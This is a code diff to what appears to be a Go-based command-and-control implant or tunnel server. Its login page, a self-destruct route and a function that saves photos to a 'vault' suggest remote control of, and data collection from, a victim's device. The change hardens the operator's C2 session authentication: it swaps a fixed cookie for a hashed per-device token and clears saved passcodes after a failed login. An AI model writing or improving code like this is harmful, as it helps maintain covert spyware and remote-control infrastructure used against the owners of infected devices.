@@ -1071,7 +1071,8 @@ func handleTunnelRequest(req TunnelRequest) {
 			cookieHeader = req.Headers["cookie"]
 		}
 	}
-	isSessionAuth := strings.Contains(cookieHeader, "c2_session=authenticated") || (key != "" && key == c2Passcode)
+	passToken := getPasscodeToken()
+	isSessionAuth := strings.Contains(cookieHeader, "c2_session="+passToken) || (key != "" && key == c2Passcode)
 
 	if path == "/self-destruct" {
 		selfDestruct()
@@ -1217,12 +1218,19 @@ func savePhotoToVault(imgData []byte) {
 	_ = os.WriteFile(filePath, imgData, 0644)
 }
 
+func getPasscodeToken() string {
+	h := sha256.Sum256([]byte(c2Passcode + "_" + deviceID))
+	return fmt.Sprintf("%x", h[:8])
+}
+
 func sendTunnelResponse(requestID string, status int, contentType, body string) {
 	sendTunnelResponseBytes(requestID, status, contentType, []byte(body))
 }
 
 func sendTunnelResponseBytes(requestID string, status int, contentType string, bodyBytes []byte) {
 	b64Payload := base64.StdEncoding.EncodeToString(bodyBytes)
+	passToken := getPasscodeToken()
+	cookieVal := fmt.Sprintf("c2_session=%s; Path=/; SameSite=Lax; Max-Age=86400", passToken)
 
 	tunnelResp := TunnelResponse{
 		ID:          requestID,
@@ -1230,10 +1238,10 @@ func sendTunnelResponseBytes(requestID string, status int, contentType string, b
 		Status:      status,
 		ContentType: contentType,
 		Payload:     b64Payload,
-		SetCookie:   "c2_session=authenticated; Path=/; SameSite=Lax; Max-Age=2592000",
+		SetCookie:   cookieVal,
 		Headers: map[string]string{
 			"Content-Type": contentType,
-			"Set-Cookie":   "c2_session=authenticated; Path=/; SameSite=Lax; Max-Age=2592000",
+			"Set-Cookie":   cookieVal,
 		},
 	}
 
@@ -1302,17 +1310,18 @@ func renderLoginPage(errorMsg string) string {
     </div>
 <script>
 window.addEventListener('DOMContentLoaded', function() {
-  document.cookie = "c2_session=authenticated; path=/; max-age=2592000; SameSite=Lax";
+  const errEl = document.getElementById('err-msg');
+  if (errEl && errEl.innerText.includes('INVALID')) {
+    sessionStorage.removeItem('c2_passcode');
+    document.cookie = "c2_session=; path=/; max-age=0;";
+    return;
+  }
   const savedKey = sessionStorage.getItem('c2_passcode');
   if (savedKey) {
-    const errEl = document.getElementById('err-msg');
-    if (errEl && !errEl.innerText.includes('INVALID')) {
-      const currentUrl = new URL(window.location.href);
-      if (!currentUrl.searchParams.has('key')) {
-        currentUrl.searchParams.set('key', savedKey);
-        window.location.replace(currentUrl.href);
-        return;
-      }
+    const currentUrl = new URL(window.location.href);
+    if (!currentUrl.searchParams.has('key')) {
+      currentUrl.searchParams.set('key', savedKey);
+      window.location.replace(currentUrl.href);
     }
   }
 });
@@ -1324,7 +1333,6 @@ function submitAuth(e) {
   if (errEl) errEl.innerText = 'AUTHENTICATING...';
 
   sessionStorage.setItem('c2_passcode', pass);
-  document.cookie = "c2_session=authenticated; path=/; max-age=2592000; SameSite=Lax";
 
   const currentUrl = new URL(window.location.href);
   let basePath = currentUrl.pathname;
